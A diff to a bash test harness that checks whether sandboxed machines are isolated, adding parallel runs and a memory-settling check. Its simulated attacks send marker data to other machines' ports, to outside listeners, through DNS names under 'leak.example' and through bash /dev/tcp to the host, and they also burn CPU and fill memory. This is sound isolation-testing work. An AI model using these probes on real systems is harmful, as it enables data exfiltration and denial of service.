@@ -115,7 +115,8 @@ else
     on_server() { bash -s -- "$@"; }
     free_now() { echo 0; }
     taken() {
-        for _ in $(seq 40); do inside "$1" cat /sys/fs/cgroup/memory.current; sleep 0.5; done |
+        # The kernel may end the whole container. Then the numbers until there count.
+        for _ in $(seq 40); do inside "$1" cat /sys/fs/cgroup/memory.current 2>/dev/null || break; sleep 0.25; done |
             sort -n | tail -1 | awk '{print int($1 / 1048576)}'
     }
 fi
@@ -125,11 +126,20 @@ row() { # ATTACK WHAT WITHOUT EXPECTED SEEN [NOTE]
     jq -nc --arg attack "$1" --arg what "$2" --arg without "$3" --arg expected "$4" --arg seen "$5" --arg note "${6:-}" \
         '{attack: $attack, what: $what, without: [$without | select(. != "")], expected: $expected, seen: $seen}
         + if $note == "" then {} else {note: $note} end' | tee -a "$work/rows" >&2
-    [ "$4" = "$5" ] || { say "FAILED  $1: wanted $4, saw $5"; failed=1; }
+    [ "$4" = "$5" ] || { say "FAILED  $1: wanted $4, saw $5"; failed=1; return 1; }
+}
+# A row whose attack is tried until its mark arrives: ATTACK WHAT WITHOUT EXPECTED HEARD... -- COMMAND...
+tried() {
+    local seen
+    seen=$(tries "${@:5}")
+    row "${@:1:4}" "$seen"
 }
 soon() { for _ in $(seq 50); do if "$@"; then return; fi; sleep 0.2; done; return 1; }
 quietly() { "$@" >/dev/null 2>&1; }
-mark() { MARK=$(random); }
+# These attacks don't disturb each other, so they run side by side. Each has a mark of its own.
+pids=()
+beside() { { MARK=$(random); "$@"; } & pids+=($!); }
+all_over() { local pid; for pid in "${pids[@]}"; do wait "$pid" || failed=1; done; pids=(); }
 
 # The attacker tries until the mark arrives, five times at most: a new fork's network needs a moment.
 # `heard` says whether it did, where nobody hostile can change the answer.
@@ -228,44 +238,37 @@ for id in "$ben" "$data"; do
     soon quietly inside "$id" php "$PAGE" reach tcp 127.0.0.1 5432 ready || die "no listener on 5432"
 done
 
-say "== X5: another fork"
-what='the web server of another fork'
+say "== X5, X6, X7: another fork, the outside, the database, the server"
 get() { hostile "$1" reach tcp "$ben_at" 80 "GET /$MARK HTTP/1.0"$'\r\n\r\n'; }
-mark; row X5 "$what" '' stopped "$(tries in_web_log "$ben" -- get "$ana")"
-mark; row X5 "$what" 'one network for each fork' works "$(tries in_web_log "$ben" -- get "$near_ben")"
+says() { hostile "$1" reach "$2" "$3" "$4" "$MARK"$'\n'; } # MACHINE tcp|udp HOST PORT
+what='the web server of another fork'
+beside tried X5 "$what" '' stopped in_web_log "$ben" -- get "$ana"
+beside tried X5 "$what" 'one network for each fork' works in_web_log "$ben" -- get "$near_ben"
 what='another port of another fork'
-mark; row X5 "$what" '' stopped "$(tries at_port "$ben" 5432 -- hostile "$ana" reach tcp "$ben_at" 5432 "$MARK"$'\n')"
-mark; row X5 "$what" 'one network for each fork' works "$(tries at_port "$ben" 5432 -- hostile "$near_ben" reach tcp "$ben_at" 5432 "$MARK"$'\n')"
-
-say "== X6a: the outside"
+beside tried X5 "$what" '' stopped at_port "$ben" 5432 -- says "$ana" tcp "$ben_at" 5432
+beside tried X5 "$what" 'one network for each fork' works at_port "$ben" 5432 -- says "$near_ben" tcp "$ben_at" 5432
 for kind in tcp udp; do
     what="a listener outside, over $kind"
-    mark; row X6a "$what" '' stopped "$(tries outside_heard "$kind" -- hostile "$ana" reach "$kind" "$OUT" "$PORT" "$MARK"$'\n')"
-    mark; row X6a "$what" 'egress none' works "$(tries outside_heard "$kind" -- hostile "$open" reach "$kind" "$OUT" "$PORT" "$MARK"$'\n')"
+    beside tried X6a "$what" '' stopped outside_heard "$kind" -- says "$ana" "$kind" "$OUT" "$PORT"
+    beside tried X6a "$what" 'egress none' works outside_heard "$kind" -- says "$open" "$kind" "$OUT" "$PORT"
 done
-
-if [ -n "$live" ]; then
-    say "== X6b: data in the name of a question"
-    what='data in the name of a DNS question'
-    mark; row X6b "$what" '' stopped "$(tries server_heard names -- hostile "$ana" name "$MARK.leak.example")"
-    mark; row X6b "$what" 'egress none' works "$(tries server_heard names -- hostile "$open" name "$MARK.leak.example")"
-fi
-
-say "== X7a: the database"
 what='the port of the database'
-mark; row X7a "$what" '' stopped "$(tries at_port "$data" 5432 -- hostile "$ana" reach tcp "$data_at" 5432 "$MARK"$'\n')"
-mark; row X7a "$what" 'a network for the database alone' works "$(tries at_port "$data" 5432 -- hostile "$near_data" reach tcp "$data_at" 5432 "$MARK"$'\n')"
-
+beside tried X7a "$what" '' stopped at_port "$data" 5432 -- says "$ana" tcp "$data_at" 5432
+beside tried X7a "$what" 'a network for the database alone' works at_port "$data" 5432 -- says "$near_data" tcp "$data_at" 5432
 if [ -n "$live" ]; then
-    say "== X7b: a program on the server"
+    asks_for() { hostile "$1" name "$MARK.leak.example"; }
+    what='data in the name of a DNS question'
+    beside tried X6b "$what" '' stopped server_heard names -- asks_for "$ana"
+    beside tried X6b "$what" 'egress none' works server_heard names -- asks_for "$open"
     for at in 10.0.2.15 10.64.0.1; do
         what="a program on the server, at $at"
-        mark; row X7b "$what" '' stopped "$(tries server_heard server -- hostile "$ana" reach tcp "$at" "$PORT" "$MARK"$'\n')"
-        mark; row X7b "$what, with egress to everything" '' stopped "$(tries server_heard server -- hostile "$open" reach tcp "$at" "$PORT" "$MARK"$'\n')"
+        beside tried X7b "$what" '' stopped server_heard server -- says "$ana" tcp "$at" "$PORT"
+        beside tried X7b "$what, with egress to everything" '' stopped server_heard server -- says "$open" tcp "$at" "$PORT"
     done
     from_server() { in_vm "echo $MARK | timeout 3 bash -c 'cat >/dev/tcp/10.0.2.15/$PORT'"; }
-    mark; row X7b 'the same call from the server itself' 'being a machine (no switch, see README.md)' works "$(tries server_heard server -- from_server)"
+    beside tried X7b 'the same call from the server itself' 'being a machine (no switch, see README.md)' works server_heard server -- from_server
 fi
+all_over
 
 say "== X11b: the processor"
 # The page as the server sees it, in microseconds: the middle of 15 times, and the best of three such rounds,
@@ -287,15 +290,30 @@ while_burning() { # MACHINE: what Ben sees meanwhile. "Works" is five times as l
     note="Ben's page: $quiet us before, $now us during"
 }
 what="all of the processor, so that the other person's page is five times slower"
-while_burning "$ana"; row X11b "$what" '' stopped "$seen" "$note"
-while_burning "$ben"; row X11b "$what" 'a machine for each person' works "$seen" "$note"
+while_burning "$ana"; row X11b "$what" '' stopped "$seen" "$note" || true
+while_burning "$ben"; row X11b "$what" 'a machine for each person' works "$seen" "$note" || true
 
 say "== X11b: the memory"
 large=$(whole large "$of_open" 1536M)
 soon quietly answers "$large" || die "the large machine does not answer"
-sleep 2 # until it has taken what it needs for itself
+# A machine that gave its memory back only now would hide what the next one takes. So nothing is measured
+# before the free memory has stood still for 3 seconds.
+settles() {
+    [ -n "$live" ] || return 0
+    local before now still=0
+    before=$(free_now)
+    for _ in $(seq 60); do
+        sleep 1
+        now=$(free_now)
+        if [ $((now - before)) -le 8 ] && [ $((before - now)) -le 8 ]; then still=$((still + 1)); else still=0; fi
+        [ "$still" -lt 3 ] || return 0
+        before=$now
+    done
+    die "the free memory of the server does not stand still"
+}
 while_filling() { # MACHINE: what the server loses. "Works" is most of what the attacker wanted.
     local free got filling
+    settles
     free=$(free_now)
     hostile "$1" fill "$TOO_MUCH" 8 22 >/dev/null 2>&1 &
     filling=$!
@@ -304,12 +322,12 @@ while_filling() { # MACHINE: what the server loses. "Works" is most of what the 
     wait "$filling" || true
     if [ "$got" -ge $((TOO_MUCH * 85 / 100)) ]; then seen=works; else seen=stopped; fi
     [ "$got" -ge 300 ] || die "it took only $got MiB, so the attack itself does not work"
-    note="it took $got MiB of the server, and wanted $TOO_MUCH. $note"
+    note="it took $got MiB of the server (free before: $free), and wanted $TOO_MUCH. $note"
 }
 what="$TOO_MUCH MiB of the server's memory"
-while_filling "$ana"; row X11b "$what" '' stopped "$seen" "$note"
+while_filling "$ana"; row X11b "$what" '' stopped "$seen" "$note" || true
 [[ $note = *"page answers" ]] || failed=1
-while_filling "$large"; row X11b "$what" 'the size of a fork (512 MiB)' works "$seen" "$note"
+while_filling "$large"; row X11b "$what" 'the size of a fork (512 MiB)' works "$seen" "$note" || true
 
 if [ -n "$live" ]; then
     mkdir -p "$HERE/results"
